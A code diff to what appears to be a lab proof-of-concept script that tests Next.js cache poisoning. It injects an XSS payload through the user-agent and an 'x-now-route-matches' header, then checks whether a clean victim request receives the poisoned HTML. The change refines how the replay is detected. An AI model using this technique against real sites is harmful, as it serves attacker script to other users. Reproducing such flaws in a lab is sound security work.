@@ -22,12 +22,23 @@ function extractAnnouncement(body) {
     try {
         return JSON.parse(body)?.pageProps?.announcementHtml ?? null;
     } catch {
+        return body.includes(payload) ? payload : null;
+    }
+}
+
+function extractRenderId(body) {
+    const htmlMatch = body.match(/<dd id="render-id">([^<]+)<\/dd>/);
+    if (htmlMatch) return htmlMatch[1];
+
+    try {
+        return JSON.parse(body)?.pageProps?.renderId ?? null;
+    } catch {
         return null;
     }
 }
 
 const baseline = await request('/xss', { 'user-agent': 'LAB07-XSS-BASELINE' });
-const poison = await request('/xss?__nextDataReq=1', {
+const poison = await request('/xss', {
     'x-now-route-matches': '1',
     'user-agent': payload
 });
@@ -35,17 +46,21 @@ const victim = await request('/xss', { 'user-agent': 'CLEAN-VICTIM' });
 
 const poisonAnnouncement = extractAnnouncement(poison.body);
 const victimAnnouncement = extractAnnouncement(victim.body);
+const poisonRenderId = extractRenderId(poison.body);
+const victimRenderId = extractRenderId(victim.body);
 const replayedPayload =
     poisonAnnouncement === payload &&
     victimAnnouncement === payload &&
+    poisonRenderId &&
+    poisonRenderId === victimRenderId &&
     poison.digest === victim.digest;
 const result = {
     baseUrl,
     nextVersion: process.env.NEXT_VERSION || 'unknown',
     payload,
-    baseline: { ...baseline, body: undefined },
-    poison: { ...poison, body: undefined },
-    victim: { ...victim, body: undefined },
+    baseline: { ...baseline, body: undefined, renderId: extractRenderId(baseline.body) },
+    poison: { ...poison, body: undefined, renderId: poisonRenderId },
+    victim: { ...victim, body: undefined, renderId: victimRenderId },
     nativeReplay: replayedPayload,
     replayServedAsHtml: replayedPayload && Boolean(victim.contentType?.includes('text/html'))
 };
